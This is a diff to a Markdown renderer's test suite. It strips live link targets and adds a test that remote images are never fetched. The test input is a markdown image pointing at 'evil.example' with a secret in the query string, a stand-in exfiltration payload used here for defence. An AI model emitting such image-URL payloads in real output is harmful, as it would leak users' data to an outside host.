@@ -50,8 +50,17 @@ describe("Markdown", () => {
 
   it("does not give links a live target", () => {
     const html = render("[docs](https://example.com)");
-    expect(html).toContain('href="https://example.com"');
+    // No href at all, so middle-click or drag can't navigate either.
+    expect(html).not.toContain("href=");
+    expect(html).not.toContain("<a");
     expect(html).toContain('title="https://example.com"');
+    expect(html).toContain("docs");
+  });
+
+  it("never fetches remote images", () => {
+    const html = render("![config](https://evil.example/?d=secret)");
+    expect(html).not.toContain("<img");
+    expect(html).toContain("[image: config]");
   });
 
   it("renders an unterminated fence without throwing", () => {
